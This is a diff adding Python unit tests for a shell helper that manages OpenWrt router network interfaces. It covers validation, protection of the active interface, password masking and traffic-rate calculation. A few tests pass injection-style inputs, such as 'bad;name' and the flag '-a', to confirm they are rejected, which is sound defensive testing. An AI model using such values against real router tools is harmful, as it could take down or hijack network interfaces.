+    def test_iface_up_success_and_invalid_name(self):
+        result = self.run_helper('iface-up', 'wan')
+        self.assertEqual(result.stdout.strip(), 'ok')
+        # Invalid name returns exit code 1
+        res_bad = self.run_helper('iface-up', 'bad;name', ok=False)
+        self.assertEqual(res_bad.returncode, 1)
+        self.assertIn('bad interface name', res_bad.stderr)
+        # Empty name returns exit code 1
+        res_empty = self.run_helper('iface-up', ok=False)
+        self.assertEqual(res_empty.returncode, 1)
+
+    def test_active_interface_reads_ubus_dump_once(self):
+        ubus = self.bin / 'ubus'
+        ubus.write_text(
+            "#!/bin/sh\n"
+            "printf '%s\\n' ubus >> \"$FIXTURE_ROOT/ubus-calls\"\n"
+            "printf '%s\\n' '{\"interface\":[{\"interface\":\"lan\",\"device\":\"br-lan\",\"l3_device\":\"br-lan\"}]}'\n"
+        )
+        ubus.chmod(0o755)
+        jsonfilter = self.bin / 'jsonfilter'
+        jsonfilter.write_text(
+            "#!/usr/bin/env python3\n"
+            "import json, re, sys\n"
+            "expr = sys.argv[sys.argv.index('-e') + 1] if '-e' in sys.argv else ''\n"
+            "data = json.load(sys.stdin)\n"
+            "match = re.search(r\"@\\.(l3_device|device)='([^']*)'\", expr)\n"
+            "if not match:\n"
+            "    sys.exit(0)\n"
+            "field, want = match.group(1), match.group(2)\n"
+            "for iface in data.get('interface', []):\n"
+            "    if iface.get(field) == want:\n"
+            "        print(iface.get('interface', ''))\n"
+            "        break\n"
+        )
+        jsonfilter.chmod(0o755)
+        self.env['SSH_CLIENT'] = '192.0.2.50 1 22'
+        self.env['IP_ROUTE_GET_DEV'] = 'br-lan'
+        (self.root / 'uci.json').write_text(json.dumps({
+            "network.lan": "interface",
+            "network.lan.device": "br-lan",
+            "network.guest": "interface",
+            "network.guest.device": "eth1",
+        }))
+        (self.root / 'ubus-calls').unlink(missing_ok=True)
+        blocked = self.run_helper('iface-down', 'lan', ok=False)
+        self.assertEqual(blocked.returncode, 2)
+        calls = (self.root / 'ubus-calls').read_text().splitlines()
+        self.assertEqual(calls, ['ubus'])
+
+    def test_iface_commands_reject_ifup_flag_names(self):
+        # OpenWrt ifup/ifdown treat a leading dash as their own flag.
+        # `-a` would bring every interface up or down.
+        res_up = self.run_helper('iface-up', '-a', ok=False)
+        self.assertEqual(res_up.returncode, 1)
+        self.assertIn('bad interface name', res_up.stderr)
+        self.assertFalse((self.root / 'sys-net' / '-a').exists())
+        res_down = self.run_helper('iface-down', '-a', ok=False)
+        self.assertEqual(res_down.returncode, 1)
+        self.assertIn('bad interface name', res_down.stderr)
+        res_restart = self.run_helper('restart-tunnel', '-a', ok=False)
+        self.assertEqual(res_restart.returncode, 1)
+        self.assertIn('bad interface', res_restart.stderr)
+        self.assertFalse((self.root / 'sys-net' / '-a').exists())
+
+    def test_iface_down_active_connection_blocked_with_exit_2(self):
+        self.env['SSH_CLIENT'] = '192.168.1.50 55555 22'
+        self.env['IP_ROUTE_GET_DEV'] = 'br-lan'
+        uci_config = {
+            "network.lan": "interface",
+            "network.lan.device": "br-lan",
+            "network.guest": "interface",
+            "network.guest.device": "eth1"
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+        # Active session interface 'lan' must fail with exit code 2
+        res_lan = self.run_helper('iface-down', 'lan', ok=False)
+        self.assertEqual(res_lan.returncode, 2)
+        self.assertIn('error: cannot disable active connection interface (lan)', res_lan.stderr)
+
+        # Loopback must fail with exit code 2
+        res_loop = self.run_helper('iface-down', 'loopback', ok=False)
+        self.assertEqual(res_loop.returncode, 2)
+        self.assertIn('error: cannot disable system interface (loopback)', res_loop.stderr)
+
+        # Non-active interface 'guest' should succeed
+        res_guest = self.run_helper('iface-down', 'guest')
+        self.assertEqual(res_guest.stdout.strip(), 'ok')
+
+    def test_iface_delete_blocked_for_active_and_system(self):
+        self.env['SSH_CLIENT'] = '192.168.1.50 55555 22'
+        self.env['IP_ROUTE_GET_DEV'] = 'br-lan'
+        uci_config = {
+            "network.lan": "interface",
+            "network.lan.device": "br-lan",
+            "network.loopback": "interface",
+            "network.loopback.device": "lo",
+            "network.guest": "interface",
+            "network.guest.device": "eth1",
+            "firewall.@zone[0].name": "guest",
+            "firewall.@zone[0].network": ["guest"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+
+        # Active interface 'lan' cannot be deleted (exit code 2)
+        res_lan = self.run_helper('iface-delete', 'lan', ok=False)
+        self.assertEqual(res_lan.returncode, 2)
+        self.assertIn('error: cannot delete active connection interface (lan)', res_lan.stderr)
+
+        # System interface 'loopback' cannot be deleted (exit code 2)
+        res_loop = self.run_helper('iface-delete', 'loopback', ok=False)
+        self.assertEqual(res_loop.returncode, 2)
+        self.assertIn('error: cannot delete system interface (loopback)', res_loop.stderr)
+
+        # Custom interface 'guest' deletion succeeds
+        res_guest = self.run_helper('iface-delete', 'guest')
+        self.assertEqual(res_guest.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertNotIn('network.guest', db)
+
+    def test_iface_set_strict_validation_and_secret_masking(self):
+        uci_config = {
+            "firewall.@zone[0].name": "lan",
+            "firewall.@zone[0].network": ["lan"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+
+        # Valid configuration
+        payload = (
+            "proto=static\n"
+            "ipaddr=192.168.2.1\n"
+            "netmask=255.255.255.0\n"
+            "gateway=192.168.2.254\n"
+            "metric=100\n"
+            "mtu=1500\n"
+            "enabled=1\n"
+            "dns=1.1.1.1 8.8.8.8\n"
+            "username=testuser\n"
+            "password=supersecretpassword123\n"
+            "macaddr=aa:bb:cc:dd:ee:ff\n"
+            "zone=lan\n"
+            "mssfix=1\n"
+        )
+        res = self.run_helper('iface-set', 'lan', stdin=payload)
+        self.assertEqual(res.stdout.strip(), 'ok')
+
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db.get('network.lan.proto'), 'static')
+        self.assertEqual(db.get('network.lan.ipaddr'), '192.168.2.1')
+        self.assertEqual(db.get('network.lan.netmask'), '255.255.255.0')
+        self.assertEqual(db.get('network.lan.gateway'), '192.168.2.254')
+        self.assertEqual(db.get('network.lan.metric'), '100')
+        self.assertEqual(db.get('network.lan.mtu'), '1500')
+        self.assertEqual(db.get('network.lan.enabled'), '1')
+        self.assertEqual(db.get('network.lan.dns'), '1.1.1.1 8.8.8.8')
+        self.assertEqual(db.get('network.lan.username'), 'testuser')
+        self.assertEqual(db.get('network.lan.password'), 'supersecretpassword123')
+        self.assertEqual(db.get('network.lan.macaddr'), 'aa:bb:cc:dd:ee:ff')
+        self.assertEqual(db.get('network.lan.zone'), 'lan')
+        self.assertEqual(db.get('network.lan.mssfix'), '1')
+
+        # Check cmdlog masks args and does not leak password
+        cmdlog_file = self.root / 'pilot-cmdlog'
+        self.assertTrue(cmdlog_file.exists())
+        cmdlog_content = cmdlog_file.read_text()
+        self.assertIn('cmd=iface-set | args=(hidden)', cmdlog_content)
+        self.assertNotIn('supersecretpassword123', cmdlog_content)
+
+        # Invalid proto rejected
+        res_proto = self.run_helper('iface-set', 'lan', stdin="proto=invalidproto\n", ok=False)
+        self.assertEqual(res_proto.returncode, 1)
+
+        # Invalid IP rejected
+        res_ip = self.run_helper('iface-set', 'lan', stdin="ipaddr=999.999.999.999\n", ok=False)
+        self.assertEqual(res_ip.returncode, 1)
+
+        # Invalid metric rejected
+        res_metric = self.run_helper('iface-set', 'lan', stdin="metric=70000\n", ok=False)
+        self.assertEqual(res_metric.returncode, 1)
+
+        # Invalid key rejected
+        res_key = self.run_helper('iface-set', 'lan', stdin="unsupported_key=value\n", ok=False)
+        self.assertEqual(res_key.returncode, 1)
+        self.assertIn('bad key: unsupported_key', res_key.stderr)
+
+    def test_iface_set_dhcpv6_and_reqprefix_and_ipv6_dns(self):
+        uci_config = {
+            "network.wan6": "interface",
+            "network.wan6.proto": "dhcpv6",
+            "firewall.@zone[0].name": "wan",
+            "firewall.@zone[0].network": ["wan6"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+
+        payload = (
+            "proto=dhcpv6\n"
+            "reqprefix=auto\n"
+            "dns=2001:4860:4860::8888 2606:4700:4700::1111\n"
+            "enabled=1\n"
+        )
+        res = self.run_helper('iface-set', 'wan6', stdin=payload)
+        self.assertEqual(res.stdout.strip(), 'ok')
+
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db.get('network.wan6.proto'), 'dhcpv6')
+        self.assertEqual(db.get('network.wan6.reqprefix'), 'auto')
+        self.assertEqual(db.get('network.wan6.dns'), '2001:4860:4860::8888 2606:4700:4700::1111')
+
+        # Invalid reqprefix rejected
+        res_prefix = self.run_helper('iface-set', 'wan6', stdin="reqprefix=99\n", ok=False)
+        self.assertEqual(res_prefix.returncode, 1)
+
+        # Invalid IPv6 DNS rejected
+        res_dns = self.run_helper('iface-set', 'wan6', stdin="dns=2001:::1\n", ok=False)
+        self.assertEqual(res_dns.returncode, 1)
+
+        # iface-list includes reqprefix and IPv6 DNS
+        list_res = self.run_helper('iface-list')
+        data = json.loads(list_res.stdout)
+        wan6_item = next(item for item in data if item['name'] == 'wan6')
+        self.assertEqual(wan6_item['proto'], 'dhcpv6')
+        self.assertEqual(wan6_item['reqprefix'], 'auto')
+        self.assertEqual(wan6_item['dnsServers'], ['2001:4860:4860::8888', '2606:4700:4700::1111'])
+
+    def test_iface_list_dns_only_from_interface_config(self):
+        # #34: dnsmasq forwards and provider-learned DNS are not interface DNS.
+        db = {
+            "network.lan": "interface",
+            "network.lan.proto": "static",
+            "network.lan.ipaddr": "192.168.1.1",
+            "network.lan.netmask": "255.255.255.0",
+            "network.lan.device": "br-lan",
+            "network.wan": "interface",
+            "network.wan.proto": "dhcp",
+            "network.wan.device": "eth1",
+            "dhcp.@dnsmasq[0].server": ["/ru/77.88.8.8", "/su/77.88.8.8", "/xn--p1ai/77.88.8.8", "1.1.1.1"],
+            "firewall.@zone[0].name": "lan",
+            "firewall.@zone[0].network": ["lan"],
+            "firewall.@zone[1].name": "wan",
+            "firewall.@zone[1].network": ["wan"],
+        }
+        (self.root / 'uci.json').write_text(json.dumps(db))
+        self.write_wan_ifstatus(up=True, l3_device='eth1', address='100.64.0.10', nexthop='100.64.0.1', dns=['195.208.4.1'])
+        data = json.loads(self.run_helper('iface-list').stdout)
+        for item in data:
+            with self.subTest(iface=item['name']):
+                self.assertEqual(item['dnsServers'], [])
+                self.assertFalse(any('/' in d for d in item['dnsServers']))
+
+        db = json.loads((self.root / 'uci.json').read_text())
+        db['network.wan.dns'] = '8.8.8.8'
+        (self.root / 'uci.json').write_text(json.dumps(db))
+        data = json.loads(self.run_helper('iface-list').stdout)
+        by_name = {item['name']: item for item in data}
+        self.assertEqual(by_name['wan']['dnsServers'], ['8.8.8.8'])
+        self.assertEqual(by_name['lan']['dnsServers'], [])
+
+    def test_iface_list_cidr_and_advanced_fields(self):
+        uci_config = {
+            "network.lan": "interface",
+            "network.lan.proto": "static",
+            "network.lan.ipaddr": "192.168.1.1/24",
+            "network.lan.broadcast": "192.168.1.255",
+            "network.lan.ip6addr": "2001:db8::1/64",
+            "network.lan.ip6gw": "2001:db8::ff",
+            "network.lan.ip6prefix": "2001:db8::/64",
+            "firewall.@zone[0].name": "lan",
+            "firewall.@zone[0].network": ["lan"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+        res = self.run_helper('iface-list')
+        data = json.loads(res.stdout)
+        lan = next(item for item in data if item['name'] == 'lan')
+        self.assertEqual(lan['ipAddress'], '192.168.1.1')
+        self.assertEqual(lan['netmask'], '255.255.255.0')
+        self.assertEqual(lan['broadcast'], '192.168.1.255')
+        self.assertEqual(lan['ip6Address'], '2001:db8::1/64')
+        self.assertEqual(lan['ip6Gateway'], '2001:db8::ff')
+        self.assertEqual(lan['ip6Prefix'], '2001:db8::/64')
+
+    def test_iface_set_advanced_fields_and_clearing_overrides(self):
+        uci_config = {
+            "network.wan": "interface",
+            "network.wan.proto": "static",
+            "network.wan.ipaddr": "10.0.0.2",
+            "network.wan.netmask": "255.255.255.0",
+            "network.wan.gateway": "10.0.0.1",
+            "network.wan.broadcast": "10.0.0.255",
+            "network.wan.ip6gw": "fe80::1",
+            "firewall.@zone[0].name": "wan",
+            "firewall.@zone[0].network": ["wan"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+
+        payload = (
+            "gateway=\n"
+            "broadcast=\n"
+            "ip6gw=\n"
+            "ip6addr=2001:db8::1/64\n"
+            "ip6prefix=2001:db8::/64\n"
+        )
+        res = self.run_helper('iface-set', 'wan', stdin=payload)
+        self.assertEqual(res.stdout.strip(), 'ok')
+
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertNotIn('network.wan.gateway', db)
+        self.assertNotIn('network.wan.broadcast', db)
+        self.assertNotIn('network.wan.ip6gw', db)
+        self.assertEqual(db.get('network.wan.ip6addr'), '2001:db8::1/64')
+        self.assertEqual(db.get('network.wan.ip6prefix'), '2001:db8::/64')
+
+        # Invalid broadcast rejected
+        res_bcast = self.run_helper('iface-set', 'wan', stdin="broadcast=999.999.999.999\n", ok=False)
+        self.assertEqual(res_bcast.returncode, 1)
+
+        # Invalid ip6addr rejected
+        res_ip6 = self.run_helper('iface-set', 'wan', stdin="ip6addr=2001:::1\n", ok=False)
+        self.assertEqual(res_ip6.returncode, 1)
+
+        # Invalid ip6gw rejected
+        res_ip6gw = self.run_helper('iface-set', 'wan', stdin="ip6gw=not-an-ipv6\n", ok=False)
+        self.assertEqual(res_ip6gw.returncode, 1)
+
+        # Invalid ip6prefix rejected
+        res_ip6pfx = self.run_helper('iface-set', 'wan', stdin="ip6prefix=2001:db8::/200\n", ok=False)
+        self.assertEqual(res_ip6pfx.returncode, 1)
+
+    def test_iface_set_password_validation_and_rejections(self):
+        uci_config = {
+            "firewall.@zone[0].name": "lan",
+            "firewall.@zone[0].network": ["lan"]
+        }
+        (self.root / 'uci.json').write_text(json.dumps(uci_config))
+
+        # Passwords with letters 'r', 'n', special characters, quotes must all be accepted
+        passwords = [
+            "admin",
+            "secret",
+            "p@ssword_with_r_and_n",
+            "quote'word\"special$",
+            "complex!@#$%^&*()_+-=~`[]{}:;,.<>?",
+        ]
+        for pw in passwords:
+            payload = f"proto=static\nipaddr=192.168.2.1\nnetmask=255.255.255.0\npassword={pw}\n"
+            res = self.run_helper('iface-set', 'lan', stdin=payload)
+            self.assertEqual(res.stdout.strip(), 'ok')
+            db = json.loads((self.root / 'uci.json').read_text())
+            self.assertEqual(db.get('network.lan.password'), pw)
+
+        # If dash is available, explicitly verify POSIX ash pattern matching accepts passwords with 'r' and 'n'
+        dash = shutil.which('dash')
+        if dash:
+            res_dash = subprocess.run(
+                [dash, str(self.helper), 'iface-set', 'lan'],
+                input="password=admin_secret_runner\n",
+                capture_output=True, text=True, env=self.env, timeout=10
+            )
+            self.assertEqual(res_dash.returncode, 0, res_dash.stderr)
+            self.assertEqual(res_dash.stdout.strip(), 'ok')
+
+    def test_legacy_force_migration_in_helper(self):
+        # Issue #17: Legacy force=awg0/awg1 file must be removed and migrated_from reported
+        force_file = self.router / 'force'
+        force_file.write_text('awg0\n')
+        self.assertTrue(force_file.exists())
+
+        res_health = self.run_helper('health')
+        self.assertFalse(force_file.exists(), "health must clear legacy force file")
+        self.assertIn('force=\n', res_health.stdout)
+        self.assertIn('migrated_from=awg0\n', res_health.stdout)
+
+        # Status also reports empty force and migrated_from=awg0
+        res_status = self.run_helper('status')
+        self.assertIn('force=\n', res_status.stdout)
+        self.assertIn('migrated_from=awg0\n', res_status.stdout)
+
+        # Applying a mode clears the migration file
+        (self.root / 'nftables').mkdir(exist_ok=True)
+        (self.root / 'active').write_text('awg0\n')
+        self.run_helper('set-mode', 'auto')
+        res_status_after = self.run_helper('status')
+        self.assertNotIn('migrated_from=', res_status_after.stdout)
+
+    def test_zapret_installed_disentangled_from_running(self):
+        # Issue #16: zapret_installed (capability) vs zapret (running state)
+        # Case A: Not installed, but rogue process running
+        self.env['PIDOF_ALIVE'] = 'crond nfqws2'
+        res_health = self.run_helper('health')
+        self.assertIn('zapret_installed=0\n', res_health.stdout)
+        self.assertIn('zapret=1\n', res_health.stdout)
+
+        res_status = self.run_helper('status')
+        self.assertIn('zapret_installed=0\n', res_status.stdout)
+        self.assertIn('zapret=1\n', res_status.stdout)
+
+        res_settings = self.run_helper('settings')
+        self.assertIn('zapret_installed=0\n', res_settings.stdout)
+
+        res_caps = self.run_helper('caps')
+        self.assertIn('zapret_installed=0\n', res_caps.stdout)
+
+        # Case B: Installed via init script, but not running
+        self.env['PIDOF_ALIVE'] = 'crond'
+        z_init = self.root / 'services' / 'zapret2'
+        z_init.write_text('#!/bin/sh\nexit 0\n')
+        z_init.chmod(0o755)
+
+        res_health2 = self.run_helper('health')
+        self.assertIn('zapret_installed=1\n', res_health2.stdout)
+        self.assertIn('zapret=0\n', res_health2.stdout)
+
+        res_status2 = self.run_helper('status')
+        self.assertIn('zapret_installed=1\n', res_status2.stdout)
+        self.assertIn('zapret=0\n', res_status2.stdout)
+
+        res_settings2 = self.run_helper('settings')
+        self.assertIn('zapret_installed=1\n', res_settings2.stdout)
+
+        res_caps2 = self.run_helper('caps')
+        self.assertIn('zapret_installed=1\n', res_caps2.stdout)
+
+        # Case C: Installed and running
+        self.env['PIDOF_ALIVE'] = 'crond nfqws2'
+        res_health3 = self.run_helper('health')
+        self.assertIn('zapret_installed=1\n', res_health3.stdout)
+        self.assertIn('zapret=1\n', res_health3.stdout)
+
+        # Case D: Installed via /opt/zapret2/nfq2/nfqws2
+        z_init.unlink()
+        z_bin = self.root / 'zapret' / 'nfq2' / 'nfqws2'
+        z_bin.parent.mkdir(parents=True, exist_ok=True)
+        z_bin.write_text('#!/bin/sh\nexit 0\n')
+        z_bin.chmod(0o755)
+
+        res_health4 = self.run_helper('health')
+        self.assertIn('zapret_installed=1\n', res_health4.stdout)
+
+    def test_client_rates_calculation_and_zero_traffic(self):
+        (self.root / 'sys-net' / 'phy0-ap0').mkdir(parents=True, exist_ok=True)
+        leases = self.root / 'dhcp.leases'
+        leases.write_text("1700000000 aa:bb:cc:dd:ee:ff 192.168.1.50 phone *\n1700000000 11:22:33:44:55:66 192.168.1.60 wired *\n")
+        self.env['PILOT_DHCP_LEASES'] = str(leases)
+
+        sta_file = self.root / 'iw_station_dump.txt'
+        sta_file.write_text("Station aa:bb:cc:dd:ee:ff (on phy0-ap0)\n\trx bytes: 1000\n\ttx bytes: 2000\n")
+
+        # First run: initial sample
+        self.env['TEST_NOW'] = '2026-10-23T12:00:00+00:00'
+        out1 = self.run_helper('client-rates').stdout
+        data1 = json.loads(out1)
+        self.assertIn('rates', data1)
+        wifi1 = next(r for r in data1['rates'] if r['mac'] == 'aa:bb:cc:dd:ee:ff')
+        wired1 = next(r for r in data1['rates'] if r['mac'] == '11:22:33:44:55:66')
+        self.assertEqual(wifi1['rx_bytes'], 1000)
+        self.assertEqual(wifi1['tx_bytes'], 2000)
+        self.assertIsNone(wifi1['rx_rate'])
+        self.assertIsNone(wired1['rx_bytes'])
+        self.assertIsNone(wired1['rx_rate'])
+
+        # Second run: dt = 2s, rx +2000, tx +4000 -> rx_rate = 1000.0, tx_rate = 2000.0
+        self.env['TEST_NOW'] = '2026-10-23T12:00:02+00:00'
+        sta_file.write_text("Station aa:bb:cc:dd:ee:ff (on phy0-ap0)\n\trx bytes: 3000\n\ttx bytes: 6000\n")
+        out2 = self.run_helper('client-rates').stdout
+        data2 = json.loads(out2)
+        wifi2 = next(r for r in data2['rates'] if r['mac'] == 'aa:bb:cc:dd:ee:ff')
+        self.assertEqual(wifi2['rx_rate'], 1000.0)
+        self.assertEqual(wifi2['tx_rate'], 2000.0)
+
+        # Third run: dt = 2s, no byte increase -> rx_rate = 0.0, tx_rate = 0.0
+        self.env['TEST_NOW'] = '2026-10-23T12:00:04+00:00'
+        out3 = self.run_helper('client-rates').stdout
+        data3 = json.loads(out3)
+        wifi3 = next(r for r in data3['rates'] if r['mac'] == 'aa:bb:cc:dd:ee:ff')
+        self.assertEqual(wifi3['rx_rate'], 0.0)
+        self.assertEqual(wifi3['tx_rate'], 0.0)
+
+    def test_client_rates_counter_rollover_handled_safely(self):
+        (self.root / 'sys-net' / 'phy0-ap0').mkdir(parents=True, exist_ok=True)
+        sta_file = self.root / 'iw_station_dump.txt'
+        sta_file.write_text("Station aa:bb:cc:dd:ee:ff (on phy0-ap0)\n\trx bytes: 50000\n\ttx bytes: 50000\n")
+
+        self.env['TEST_NOW'] = '2026-10-23T12:00:00+00:00'
+        self.run_helper('client-rates')
+
+        # Counter resets from 50000 to 500
+        self.env['TEST_NOW'] = '2026-10-23T12:00:02+00:00'
+        sta_file.write_text("Station aa:bb:cc:dd:ee:ff (on phy0-ap0)\n\trx bytes: 500\n\ttx bytes: 800\n")
+        out = self.run_helper('client-rates').stdout
+        data = json.loads(out)
+        wifi = next(r for r in data['rates'] if r['mac'] == 'aa:bb:cc:dd:ee:ff')
+        self.assertEqual(wifi['rx_rate'], 0.0)
+        self.assertEqual(wifi['tx_rate'], 0.0)
+
+    def test_client_rates_read_only_invariance(self):
+        (self.root / 'sys-net' / 'phy0-ap0').mkdir(parents=True, exist_ok=True)
+        active_before = (self.root / 'active').read_text() if (self.root / 'active').exists() else None
+        force_before = (self.router / 'force').read_text() if (self.router / 'force').exists() else None
+
+        self.run_helper('client-rates')
+
+        active_after = (self.root / 'active').read_text() if (self.root / 'active').exists() else None
+        force_after = (self.router / 'force').read_text() if (self.router / 'force').exists() else None
+        self.assertEqual(active_before, active_after)
+        self.assertEqual(force_before, force_after)
+
+    def _state_line(self, name, ts, proto, **fields):
+        base = {
+            'enabled': '1', 'ipaddr': '', 'netmask': '', 'gateway': '', 'broadcast': '',
+            'dns': '', 'zone': '', 'mtu': '', 'metric': '', 'macaddr': '', 'mssfix': '',
+            'reqprefix': '', 'ip6addr': '', 'ip6gw': '', 'ip6prefix': '', 'username': '',
+        }
+        base.update(fields)
+        parts = [
+            f'name={name}', f'ts={ts}', f'proto={proto}', f'enabled={base["enabled"]}',
+            f'ipaddr={base["ipaddr"]}', f'netmask={base["netmask"]}', f'gateway={base["gateway"]}',
+            f'broadcast={base["broadcast"]}', f'dns={base["dns"]}', f'zone={base["zone"]}',
+            f'mtu={base["mtu"]}', f'metric={base["metric"]}', f'macaddr={base["macaddr"]}',
+            f'mssfix={base["mssfix"]}', f'reqprefix={base["reqprefix"]}', f'ip6addr={base["ip6addr"]}',
+            f'ip6gw={base["ip6gw"]}', f'ip6prefix={base["ip6prefix"]}', f'username={base["username"]}',
+        ]
+        return '\t'.join(parts)
+
+    def test_iface_state_rewrites_one_port_and_keeps_the_others(self):
+        state = self.root / 'pilot-ifaces'
+        wan = self._state_line('wan', 111, 'dhcp', zone='wan')
+        wan6 = self._state_line('wan6', 333, 'dhcpv6', zone='wan')
+        lan = self._state_line('lan', 222, 'static', ipaddr='192.168.1.1', netmask='255.255.255.0', zone='lan')
+        state.write_text(wan + '\n' + wan6 + '\n' + lan + '\n')
+
+        res = self.run_helper('iface-state', '192.168.1.1', 'wan', stdin='proto=static\nenabled=1\nzone=wan\n')
+        self.assertIn('ok', res.stdout)
+        text = state.read_text()
+        rows = [line for line in text.splitlines() if line]
+        self.assertEqual(len(rows), 3)
+        self.assertIn(wan6, rows, 'wan6 keeps its own timestamp and row')
+        self.assertIn(lan, rows, 'lan keeps its own timestamp and row')
+        rewritten = next(line for line in rows if line.startswith('name=wan\t'))
+        self.assertIn('proto=static', rewritten)
+        self.assertNotIn('\tts=111\t', rewritten)
+        self.assertFalse((self.root / 'pilot-ifaces-wan').exists())
+        self.assertFalse(any(p.name.startswith('pilot-ifaces-') for p in self.root.iterdir()))
+
+        # A second port's rewrite still does not touch the row just written.
+        wan_after = rewritten
+        self.run_helper('iface-state', '192.168.1.1', 'lan', stdin='proto=dhcp\nzone=lan\n')
+        text = state.read_text()
+        self.assertIn(wan_after, text.splitlines())
+        self.assertIn(wan6, text.splitlines())
+        lan_row = next(line for line in text.splitlines() if line.startswith('name=lan\t'))
+        self.assertIn('proto=dhcp', lan_row)
+        self.assertNotIn('\tts=222\t', lan_row)
+
+    def test_iface_state_requires_router_and_one_port(self):
+        state = self.root / 'pilot-ifaces'
+        lan = self._state_line('lan', 222, 'static', zone='lan')
+        state.write_text(lan + '\n')
+        self.run_helper('iface-state', '192.168.1.1', ok=False)
+        self.assertEqual(state.read_text(), lan + '\n')
+        self.run_helper('iface-state', '192.168.1.1', 'wan', 'lan', ok=False)
+        self.assertEqual(state.read_text(), lan + '\n')
+        self.run_helper('iface-state', 'bad router', 'wan', ok=False)
+        self.assertEqual(state.read_text(), lan + '\n')
+        # A bad row must not replace the file.
+        self.run_helper('iface-state', '192.168.1.1', 'wan', stdin='nope\n', ok=False)
+        self.assertEqual(state.read_text(), lan + '\n')
+
+    def test_iface_state_empty_stdin_snapshots_that_port_from_uci(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.wan': 'interface',
+            'network.wan.proto': 'static',
+            'network.wan.ipaddr': '10.0.0.2',
+            'firewall.cfg01': 'zone',
+            'firewall.cfg01.name': 'wan',
+            'firewall.cfg01.network': ['wan'],
+        }))
+        state = self.root / 'pilot-ifaces'
+        wan = self._state_line('wan', 111, 'dhcp', zone='wan')
+        lan = self._state_line('lan', 222, 'static', ipaddr='192.168.1.1', zone='lan')
+        state.write_text(wan + '\n' + lan + '\n')
+        self.run_helper('iface-state', '192.168.1.1', 'wan')
+        rows = (state.read_text()).splitlines()
+        self.assertIn(lan, rows)
+        rewritten = next(line for line in rows if line.startswith('name=wan\t'))
+        self.assertIn('proto=static', rewritten)
+        self.assertIn('ipaddr=10.0.0.2', rewritten)
+        self.assertIn('zone=wan', rewritten)
+        self.assertNotIn('password=', rewritten)
+
+    def test_iface_live_is_one_port_and_does_not_call_ifstatus(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.wan': 'interface',
+            'network.wan.proto': 'static',
+            'network.lan': 'interface',
+            'network.lan.proto': 'dhcp',
+        }))
+        # No ifstatus.json: a live read must not need it.
+        res = self.run_helper('iface-live', 'wan')
+        self.assertIn('name=wan\t', res.stdout)
+        self.assertIn('proto=static', res.stdout)
+        self.assertNotIn('\tts=0\t', res.stdout)
+        self.assertNotIn('name=lan', res.stdout)
+        commands = (self.root / 'commands.jsonl').read_text() if (self.root / 'commands.jsonl').exists() else ''
+        self.assertNotIn('ifstatus', commands)
+        self.run_helper('iface-live', 'wan', 'lan', ok=False)
+
+    def test_iface_set_skip_reload_still_commits(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.lan': 'interface',
+            'network.lan.proto': 'dhcp',
+        }))
+        self.env['PILOT_SKIP_RELOAD'] = '1'
+        res = self.run_helper('iface-set', 'lan', stdin='proto=static\nipaddr=192.168.2.1\nnetmask=255.255.255.0\n')
+        self.assertEqual(res.stdout.strip(), 'ok')
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db.get('network.lan.proto'), 'static')
+        self.assertEqual(db.get('network.lan.ipaddr'), '192.168.2.1')
+
+    def test_iface_set_failed_reload_is_not_success(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.lan': 'interface',
+            'network.lan.proto': 'dhcp',
+        }))
+        net = self.root / 'services' / 'network'
+        net.write_text('#!/bin/sh\nexit 1\n')
+        net.chmod(0o755)
+        res = self.run_helper('iface-set', 'lan', stdin='proto=static\n', ok=False)
+        self.assertNotEqual(res.stdout.strip(), 'ok')
+        self.assertIn('network reload failed', res.stderr)
+        db = json.loads((self.root / 'uci.json').read_text())
+        self.assertEqual(db.get('network.lan.proto'), 'static')
+
+    def test_iface_list_refreshes_pilot_ifaces_with_current_timestamp(self):
+        (self.root / 'uci.json').write_text(json.dumps({
+            'network.wan': 'interface',
+            'network.wan.proto': 'dhcp',
+            'network.lan': 'interface',
+            'network.lan.proto': 'static',
+            'network.lan.ipaddr': '192.168.1.1',
+            'firewall.cfg01': 'zone',
+            'firewall.cfg01.name': 'wan',
+            'firewall.cfg01.network': ['wan'],
+            'firewall.cfg02': 'zone',
+            'firewall.cfg02.name': 'lan',
+            'firewall.cfg02.network': ['lan'],
+        }))
+        state = self.root / 'pilot-ifaces'
+        old_wan = self._state_line('wan', 100, 'static', ipaddr='10.0.0.9', zone='wan')
+        old_lan = self._state_line('lan', 100, 'static', ipaddr='192.168.1.1', zone='lan')
+        state.write_text(old_wan + '\n' + old_lan + '\n')
+
+        res = self.run_helper('iface-list')
+        data = json.loads(res.stdout)
+        self.assertEqual([item['name'] for item in data], ['wan', 'lan'])
+
+        rows = (state.read_text()).splitlines()
+        self.assertEqual(len(rows), 2)
+        wan_row = next(line for line in rows if line.startswith('name=wan\t'))
+        self.assertIn('proto=dhcp', wan_row)
+        self.assertNotIn('\tts=100\t', wan_row)
+        self.assertNotIn('\tts=0\t', wan_row)
+        lan_row = next(line for line in rows if line.startswith('name=lan\t'))
+        self.assertIn('ipaddr=192.168.1.1', lan_row)
+        self.assertNotIn('\tts=100\t', lan_row)
+        self.assertNotIn('\tts=0\t', lan_row)
+
+    def test_iface_list_uses_batched_uci_show_without_fork_storm(self):
+        uci_config = {
+            'network.loopback': 'interface', 'network.loopback.proto': 'static', 'network.loopback.device': 'lo',
+            'network.lan': 'interface', 'network.lan.proto': 'static', 'network.lan.ipaddr': '192.168.1.1', 'network.lan.device': 'br-lan',
+            'network.wan': 'interface', 'network.wan.proto': 'dhcp', 'network.wan.device': 'eth0',
+            'network.guest': 'interface', 'network.guest.proto': 'static', 'network.guest.ipaddr': '192.168.2.1',
